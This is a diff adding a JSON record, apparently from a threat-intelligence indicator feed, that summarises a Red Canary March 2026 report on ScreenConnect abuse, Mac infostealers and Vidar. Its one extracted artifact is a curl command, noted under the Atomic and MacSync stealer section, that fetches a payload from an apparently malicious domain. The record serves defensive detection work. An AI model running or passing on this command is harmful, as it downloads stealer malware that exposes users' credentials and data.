@@ -1,0 +1,21 @@
+{
+ "id": "2026-03-19-red-canary-intelligence-insights-march-2026",
+ "source": "red-canary",
+ "sourceName": "Red Canary",
+ "title": "Intelligence Insights: March 2026",
+ "url": "https://redcanary.com/blog/threat-intelligence/intelligence-insights-march-2026/",
+ "published": "2026-03-19",
+ "summary": "ScreenConnect stays the course, Mac infostealers surge, and Vidar resurfaces in this month’s edition of Intelligence Insights",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "curl -kfsSL http://pressureulcerlawyer.com/curl/a66e5b9fda4fe269b1c75a5a07d57824099e940a1e59a6964abddae17e444ee3",
+   "program": "curl",
+   "section": "Studying stealers: Atomic and MacSync observations"
+  }
+ ]
+}
